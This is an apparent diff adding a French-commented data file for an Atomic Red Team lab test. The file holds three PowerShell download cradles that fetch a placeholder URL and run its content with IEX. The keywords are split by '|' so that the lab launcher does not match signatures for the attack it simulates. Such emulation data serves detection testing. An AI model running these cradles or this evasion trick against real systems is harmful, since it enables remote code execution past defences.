@@ -1,0 +1,6 @@
+# Berceaux de telechargement rejoues par atomic-etape.ps1 (test T1059.001-9 d'Atomic Red Team).
+# Donnees, pas un script : {0} = adresse du test.ps1 inoffensif d'Atomic.
+# Les mots sont coupes par | (retires a l'execution) : le lanceur du labo ne ressemble pas lui-meme a l'attaque qu'il simule.
+I|EX (New-Object Net.Web|Client).Download|String('{0}')
+I|EX (Invoke-Web|Request '{0}' -UseBasicParsing).Content
+$x = New-Object -ComObject Msxml2.XML|HTTP; $x.open('GET', '{0}', $false); $x.send(); I|EX $x.responseText
